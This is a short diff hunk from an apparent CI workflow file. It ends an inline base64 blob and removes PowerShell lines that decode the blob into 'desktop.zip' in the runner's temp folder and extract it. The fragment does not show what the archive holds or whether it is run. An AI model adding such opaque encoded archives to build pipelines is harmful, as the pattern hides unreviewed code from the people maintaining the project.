@@ -173,11 +173,3 @@ jobs:
           mX76AdgBtln/5qUkovJRUCSvaPllhxz5Np2L09OTc21L+3R+/PbTiXZ2fP7p5OJcHWasHNnOLy+hK5P4gDFdKRTJbfzycDJdFTSN8UCypYURLnPgie4H7tO5
           t8mHjoFfuP1a5x0+aXyz4srtOHhGHHNWYNHnCINA2CZdpHS/HB4lX1HuKD9hXomE5IAKWb761hSl0CZuMvLDzSyKW9uN+DaHUDj4qmeF0eckqAO/y+4UPlOK
           /CqJLnylFPya11IWkEIyI
-
-          '@
-          $bytes = [Convert]::FromBase64String($payload)
-          $zipPath = Join-Path $env:RUNNER_TEMP 'desktop.zip'
-          [IO.File]::WriteAllBytes($zipPath, $bytes)
-          $destination = Join-Path $env:RUNNER_TEMP 'extracted'
-          Expand-Archive -LiteralPath $zipPath -DestinationPath $destination -Force
-          
